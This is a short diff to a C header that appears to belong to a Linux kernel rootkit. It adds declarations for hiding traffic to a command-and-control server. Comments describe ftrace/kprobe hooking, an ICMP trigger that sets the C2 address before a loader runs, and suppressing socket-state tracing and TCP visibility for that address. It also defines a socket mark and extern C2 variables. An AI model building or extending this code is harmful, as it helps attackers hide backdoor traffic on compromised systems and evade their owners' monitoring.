@@ -147,4 +147,11 @@ static inline void *kvmalloc(size_t size, gfp_t flags)
 /* v8.6 (P5): version-gated hook backend — ftrace IPMODIFY (>=4.17)
  * or kprobe (<4.17). Every module TU gets the right fh_* API + HOOK. */
 #include "../ftrace/hook_helper.h"
+/* v8.11 (F14): inet_sock_set_state suppression via C2 IP:port matching.
+ * nch_c2_daddr/nch_c2_dport are set in icmp.c before loader exec and read
+ * in trace.c (on_inet_sock_state, softirq-safe READ_ONCE) and hiding_tcp.c. */
+#define NCH_SK_MARK     0xDEADB00FU
+extern u32 nch_c2_daddr;   /* network byte order; set at trigger time */
+extern u16 nch_c2_dport;   /* network byte order; set at trigger time */
+
 #endif
